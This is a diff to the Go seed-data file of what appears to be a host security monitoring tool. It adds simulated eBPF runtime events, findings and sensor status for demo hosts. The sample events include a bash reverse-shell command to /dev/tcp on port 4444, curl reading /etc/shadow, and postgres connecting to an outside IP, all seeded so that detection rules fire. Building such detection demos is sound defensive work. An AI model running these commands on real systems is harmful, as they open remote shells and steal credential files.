@@ -7,6 +7,8 @@ import (
 
 	"github.com/lilfrogdev/vulnfrog/internal/analyzer"
 	"github.com/lilfrogdev/vulnfrog/internal/auth"
+	"github.com/lilfrogdev/vulnfrog/internal/ebpf"
+	"github.com/lilfrogdev/vulnfrog/internal/id"
 	"github.com/lilfrogdev/vulnfrog/internal/logstore"
 	"github.com/lilfrogdev/vulnfrog/internal/models"
 	"github.com/lilfrogdev/vulnfrog/internal/store"
@@ -103,7 +105,14 @@ func Seed(ctx context.Context, st store.Store, authenticator *auth.LocalAdminAut
 			}
 		}
 		logEvents = append(logEvents, securityLogs...)
+		runtimeEvents := seedRuntimeEvents(now, seeded)
+		for _, event := range runtimeEvents {
+			logEvents = append(logEvents, ebpf.EventToLogEvent(event))
+		}
 		if err := ls.Append(ctx, wid, logEvents); err != nil {
+			return nil, err
+		}
+		if err := seedRuntimeFindings(ctx, st, wid, runtimeEvents, now); err != nil {
 			return nil, err
 		}
 	}
@@ -477,6 +486,143 @@ func seedSecurityLogs(now time.Time, hosts map[string]*models.Host) []models.Sec
 	return events
 }
 
+func seedRuntimeEvents(now time.Time, hosts map[string]*models.Host) []models.RuntimeEvent {
+	specs := []struct {
+		hostname string
+		event    models.RuntimeEvent
+	}{
+		{
+			hostname: "prod-api-1",
+			event: models.RuntimeEvent{
+				Kind: models.RuntimeKindExec, Comm: "bash", Exe: "/usr/bin/bash",
+				Args: "bash -i >& /dev/tcp/198.51.100.88/4444 0>&1",
+				PID:  4812, PPID: 2241, UID: 0, ContainerID: "a4c8e12f9b01",
+				Timestamp: now.Add(-11 * time.Minute),
+			},
+		},
+		{
+			hostname: "prod-api-1",
+			event: models.RuntimeEvent{
+				Kind: models.RuntimeKindFileOpen, Comm: "curl", Exe: "/usr/bin/curl",
+				FilePath: "/etc/shadow", PID: 4829, PPID: 4812, UID: 0,
+				Timestamp: now.Add(-9 * time.Minute),
+			},
+		},
+		{
+			hostname: "prod-db-edge-2",
+			event: models.RuntimeEvent{
+				Kind: models.RuntimeKindNetConnect, Comm: "postgres", Exe: "/usr/lib/postgresql/15/bin/postgres",
+				DestIP: "185.220.101.47", DestPort: 8443, PID: 1811, PPID: 1, UID: 114,
+				Timestamp: now.Add(-6 * time.Minute),
+			},
+		},
+		{
+			hostname: "worker-edge-3",
+			event: models.RuntimeEvent{
+				Kind: models.RuntimeKindExec, Comm: "worker", Exe: "/usr/local/bin/worker",
+				Args: "/usr/local/bin/worker --queue=edge --health", PID: 1422, PPID: 1, UID: 1000,
+				Severity: models.SeverityInfo, Timestamp: now.Add(-3 * time.Minute),
+			},
+		},
+	}
+
+	events := make([]models.RuntimeEvent, 0, len(specs))
+	for _, spec := range specs {
+		host := hosts[spec.hostname]
+		if host == nil {
+			continue
+		}
+		event := spec.event
+		event.ID = id.New("rte")
+		event.WorkspaceID = models.DefaultWorkspaceID
+		event.HostID = host.ID
+		event.Hostname = host.Hostname
+		event.SensorMode = models.RuntimeModeCoreEBPF
+		ebpf.EvaluateEvent(&event)
+		events = append(events, event)
+	}
+	return events
+}
+
+func seedRuntimeFindings(ctx context.Context, st store.Store, wid string, events []models.RuntimeEvent, now time.Time) error {
+	for _, event := range events {
+		if event.RuleID == "" {
+			continue
+		}
+		match, ok := ebpf.RuleMetadata(event.RuleID)
+		if !ok {
+			continue
+		}
+		host, err := st.GetHost(ctx, wid, event.HostID)
+		if err != nil {
+			return err
+		}
+		target := event.FilePath
+		if target == "" && event.DestIP != "" {
+			target = fmt.Sprintf("%s:%d", event.DestIP, event.DestPort)
+		}
+		if target == "" {
+			target = event.Comm
+		}
+		if target == "" {
+			target = event.Kind
+		}
+		finding := models.Finding{
+			ID:          id.New("fnd"),
+			WorkspaceID: wid,
+			HostID:      event.HostID,
+			Hostname:    event.Hostname,
+			SnapshotID:  host.LatestSnapshotID,
+			Fingerprint: analyzer.Fingerprint(host.ID, match.RuleID, target),
+			RuleID:      match.RuleID,
+			Category:    models.CategoryRuntime,
+			Severity:    match.Severity,
+			Status:      models.FindingStatusOpen,
+			Title:       match.Title,
+			Description: match.Description,
+			Evidence: map[string]any{
+				"rule_id":         match.RuleID,
+				"mitre_technique": match.MITRETechnique,
+				"pid":             event.PID,
+				"ppid":            event.PPID,
+				"uid":             event.UID,
+				"comm":            event.Comm,
+				"exe":             event.Exe,
+				"args":            event.Args,
+				"container_id":    event.ContainerID,
+				"dest_ip":         event.DestIP,
+				"dest_port":       event.DestPort,
+				"file_path":       event.FilePath,
+			},
+			Remediation: match.Remediation,
+			Controls:    analyzer.ControlsForRule(match.RuleID, string(models.CategoryRuntime)),
+			Service:     event.Comm,
+			Port:        int(event.DestPort),
+		}
+		if _, err := st.UpsertFindings(ctx, wid, event.HostID, []models.Finding{finding}, now); err != nil {
+			return err
+		}
+		if err := refreshHostPosture(ctx, st, wid, event.HostID); err != nil {
+			return err
+		}
+	}
+	return nil
+}
+
+func demoCoreEBPFSensor(kernel string, captured int64, updatedAt time.Time) *models.RuntimeSensorStatus {
+	return &models.RuntimeSensorStatus{
+		Enabled:        true,
+		Active:         true,
+		Mode:           models.RuntimeModeCoreEBPF,
+		KernelVersion:  kernel,
+		BTFAvailable:   true,
+		ProbesAttached: []string{"sched/sched_process_exec", "syscalls/sys_enter_openat", "syscalls/sys_enter_connect"},
+		EventsCaptured: captured,
+		EventsDropped:  0,
+		UpdatedAt:      updatedAt,
+	}
+}
+
 func refreshHostPosture(ctx context.Context, st store.Store, wid, hostID string) error {
 	findings, err := st.ListFindings(ctx, wid, store.FindingFilter{HostID: hostID})
 	if err != nil {
@@ -507,7 +653,7 @@ func prodAPIHost(now time.Time) hostPlan {
 		Arch:          "amd64",
 		UptimeSeconds: 1_382_400,
 		IPs:           []string{"203.0.113.41", "10.0.1.10"},
-		AgentVersion:  "0.4.0",
+		AgentVersion:  "0.5.0",
 	}
 	packages := []models.PackageInfo{
 		pkg("openssh-server", "1:9.6p1-3ubuntu13.2"),
@@ -660,6 +806,7 @@ func prodAPIHost(now time.Time) hostPlan {
 			ContainerPackages: prevContainerPackages,
 			Compliance:        compliance,
 			FIM:               demoFIMEntries(now),
+			RuntimeSensor:     demoCoreEBPFSensor(meta.Kernel, 41810, now.Add(-6*time.Hour)),
 			SnapshotMode:      models.SnapshotModeFull,
 		},
 		curr: models.SnapshotFacts{
@@ -675,6 +822,7 @@ func prodAPIHost(now time.Time) hostPlan {
 			ContainerPackages: currContainerPackages,
 			Compliance:        compliance,
 			FIM:               apiDriftedFIM(now),
+			RuntimeSensor:     demoCoreEBPFSensor(meta.Kernel, 48210, now.Add(-4*time.Minute)),
 			SnapshotMode:      models.SnapshotModeFull,
 		},
 		prevAt:      now.Add(-6 * time.Hour),
@@ -689,11 +837,11 @@ func prodDBHost(now time.Time) hostPlan {
 		OS:            "linux",
 		Distro:        "Ubuntu",
 		DistroVersion: "22.04.5 LTS",
-		Kernel:        "5.15.0-119-generic",
+		Kernel:        "6.8.0-45-generic",
 		Arch:          "amd64",
 		UptimeSeconds: 2_419_200,
 		IPs:           []string{"198.51.100.22", "10.0.1.24"},
-		AgentVersion:  "0.4.0",
+		AgentVersion:  "0.5.0",
 	}
 	packages := []models.PackageInfo{
 		pkg("postgresql-15", "15.6-0ubuntu0.22.04.1"),
@@ -803,18 +951,19 @@ func prodDBHost(now time.Time) hostPlan {
 	return hostPlan{
 		host: host,
 		prev: models.SnapshotFacts{
-			Host:         meta,
-			Ports:        prevPorts,
-			Firewall:     models.FirewallPosture{Backend: "ufw", Active: true, DefaultInbound: "deny", DefaultOutbound: "allow", Rules: []models.FirewallRule{ufwRuleFrom(22, "10.0.0.0/8")}},
-			SSH:          ssh,
-			Docker:       models.DockerPosture{Available: true, Containers: []models.DockerContainer{}},
-			Packages:     packages,
-			TLSCerts:     []models.TLSCertInfo{prevCert},
-			Processes:    prevProcesses,
-			Services:     prevServices,
-			Compliance:   compliance,
-			FIM:          demoFIMEntries(now),
-			SnapshotMode: models.SnapshotModeFull,
+			Host:          meta,
+			Ports:         prevPorts,
+			Firewall:      models.FirewallPosture{Backend: "ufw", Active: true, DefaultInbound: "deny", DefaultOutbound: "allow", Rules: []models.FirewallRule{ufwRuleFrom(22, "10.0.0.0/8")}},
+			SSH:           ssh,
+			Docker:        models.DockerPosture{Available: true, Containers: []models.DockerContainer{}},
+			Packages:      packages,
+			TLSCerts:      []models.TLSCertInfo{prevCert},
+			Processes:     prevProcesses,
+			Services:      prevServices,
+			Compliance:    compliance,
+			FIM:           demoFIMEntries(now),
+			RuntimeSensor: demoCoreEBPFSensor(meta.Kernel, 25050, now.Add(-8*time.Hour)),
+			SnapshotMode:  models.SnapshotModeFull,
 		},
 		curr: models.SnapshotFacts{
 			Host:              meta,
@@ -829,6 +978,7 @@ func prodDBHost(now time.Time) hostPlan {
 			ContainerPackages: currContainerPackages,
 			Compliance:        compliance,
 			FIM:               demoFIMEntries(now),
+			RuntimeSensor:     demoCoreEBPFSensor(meta.Kernel, 31450, now.Add(-3*time.Minute)),
 			SnapshotMode:      models.SnapshotModeFull,
 		},
 		prevAt:      now.Add(-8 * time.Hour),
@@ -847,7 +997,7 @@ func db01Host(now time.Time) hostPlan {
 		Arch:          "x86_64",
 		UptimeSeconds: 1_762_800,
 		IPs:           []string{"10.20.4.11"},
-		AgentVersion:  "0.4.0",
+		AgentVersion:  "0.5.0",
 	}
 	packages := []models.PackageInfo{
 		rpmPkg("openssh-server", "9.6p1-1.el9"),
@@ -905,19 +1055,33 @@ func db01Host(now time.Time) hostPlan {
 		{Unit: "auditd.service", ActiveState: "active", SubState: "running", Description: "Security Auditing Service", PID: 704, Process: "auditd", User: "root"},
 	}
 	facts := models.SnapshotFacts{
-		Host:         meta,
-		Ports:        []models.ListeningSocket{sshSocket, pgSocket},
-		Firewall:     models.FirewallPosture{Backend: "firewalld", Active: true, DefaultInbound: "deny", DefaultOutbound: "allow", Rules: []models.FirewallRule{ufwRuleFrom(22, "10.0.0.0/8")}},
-		SSH:          ssh,
-		Docker:       models.DockerPosture{Available: false, Containers: []models.DockerContainer{}},
-		Packages:     packages,
-		TLSCerts:     []models.TLSCertInfo{cert},
-		Processes:    processes,
-		Services:     services,
-		Compliance:   compliance,
-		FIM:          demoFIMEntries(now),
+		Host:       meta,
+		Ports:      []models.ListeningSocket{sshSocket, pgSocket},
+		Firewall:   models.FirewallPosture{Backend: "firewalld", Active: true, DefaultInbound: "deny", DefaultOutbound: "allow", Rules: []models.FirewallRule{ufwRuleFrom(22, "10.0.0.0/8")}},
+		SSH:        ssh,
+		Docker:     models.DockerPosture{Available: false, Containers: []models.DockerContainer{}},
+		Packages:   packages,
+		TLSCerts:   []models.TLSCertInfo{cert},
+		Processes:  processes,
+		Services:   services,
+		Compliance: compliance,
+		FIM:        demoFIMEntries(now),
+		RuntimeSensor: &models.RuntimeSensorStatus{
+			Enabled:        false,
+			Active:         false,
+			Mode:           models.RuntimeModeDisabled,
+			KernelVersion:  meta.Kernel,
+			BTFAvailable:   true,
+			ProbesAttached: []string{},
+			Reason:         "eBPF runtime sensor disabled by configuration",
+			UpdatedAt:      now.Add(-2 * time.Minute),
+		},
 		SnapshotMode: models.SnapshotModeFull,
 	}
+	prevFacts := facts
+	prevSensor := *facts.RuntimeSensor
+	prevSensor.UpdatedAt = now.Add(-9 * time.Hour)
+	prevFacts.RuntimeSensor = &prevSensor
 	host := models.Host{
 		ID:            "hst_demo_db_01",
 		Hostname:      meta.Hostname,
@@ -935,7 +1099,7 @@ func db01Host(now time.Time) hostPlan {
 	}
 	return hostPlan{
 		host:        host,
-		prev:        facts,
+		prev:        prevFacts,
 		curr:        facts,
 		prevAt:      now.Add(-9 * time.Hour),
 		currAt:      now.Add(-2 * time.Minute),
@@ -949,11 +1113,11 @@ func workerEdgeHost(now time.Time) hostPlan {
 		OS:            "linux",
 		Distro:        "Debian",
 		DistroVersion: "12.5",
-		Kernel:        "6.1.0-21-amd64",
+		Kernel:        "6.8.12-amd64",
 		Arch:          "amd64",
 		UptimeSeconds: 907_200,
 		IPs:           []string{"203.0.113.77", "10.0.3.30"},
-		AgentVersion:  "0.4.0",
+		AgentVersion:  "0.5.0",
 	}
 	packages := []models.PackageInfo{
 		debPkg("runc", "1.1.11"),
@@ -997,18 +1161,21 @@ func workerEdgeHost(now time.Time) hostPlan {
 		{Unit: "auditd.service", ActiveState: "active", SubState: "running", Description: "Linux Audit daemon", PID: 611, Process: "auditd", User: "root"},
 	}
 	facts := models.SnapshotFacts{
-		Host:         meta,
-		Ports:        []models.ListeningSocket{sshSocket},
-		Firewall:     models.FirewallPosture{Backend: "nftables", Active: true, DefaultInbound: "deny", DefaultOutbound: "allow", Rules: []models.FirewallRule{ufwRuleFrom(22, "10.0.0.0/8")}},
-		SSH:          ssh,
-		Docker:       models.DockerPosture{Available: false, Containers: []models.DockerContainer{}},
-		Packages:     packages,
-		Processes:    processes,
-		Services:     services,
-		Compliance:   compliance,
-		FIM:          demoFIMEntries(now),
-		SnapshotMode: models.SnapshotModeFull,
+		Host:          meta,
+		Ports:         []models.ListeningSocket{sshSocket},
+		Firewall:      models.FirewallPosture{Backend: "nftables", Active: true, DefaultInbound: "deny", DefaultOutbound: "allow", Rules: []models.FirewallRule{ufwRuleFrom(22, "10.0.0.0/8")}},
+		SSH:           ssh,
+		Docker:        models.DockerPosture{Available: false, Containers: []models.DockerContainer{}},
+		Packages:      packages,
+		Processes:     processes,
+		Services:      services,
+		Compliance:    compliance,
+		FIM:           demoFIMEntries(now),
+		RuntimeSensor: demoCoreEBPFSensor(meta.Kernel, 19840, now.Add(-90*time.Second)),
+		SnapshotMode:  models.SnapshotModeFull,
 	}
+	prevFacts := facts
+	prevFacts.RuntimeSensor = demoCoreEBPFSensor(meta.Kernel, 13440, now.Add(-7*time.Hour))
 	host := models.Host{
 		ID:            "hst_demo_worker_edge_3",
 		Hostname:      meta.Hostname,
@@ -1026,7 +1193,7 @@ func workerEdgeHost(now time.Time) hostPlan {
 	}
 	return hostPlan{
 		host:        host,
-		prev:        facts,
+		prev:        prevFacts,
 		curr:        facts,
 		prevAt:      now.Add(-7 * time.Hour),
 		currAt:      now.Add(-90 * time.Second),
